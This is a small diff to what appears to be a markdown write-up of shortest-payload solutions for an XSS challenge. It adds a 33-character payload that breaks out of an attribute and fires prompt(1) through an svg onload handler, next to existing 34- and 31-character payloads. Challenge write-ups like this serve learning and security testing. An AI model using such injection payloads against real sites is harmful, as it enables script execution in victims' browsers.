@@ -360,6 +360,11 @@ The following is a **34 chars** solution:
 "><svg/a=#"onload='/*#*/prompt(1)'
 ```
 
+**33 chars**, using ES6 template literals:
+```html
+"><svg a=#"onload='`#`;prompt(1)'
+```
+
 **31 chars**, MSIE specific solution:
 
 ```html
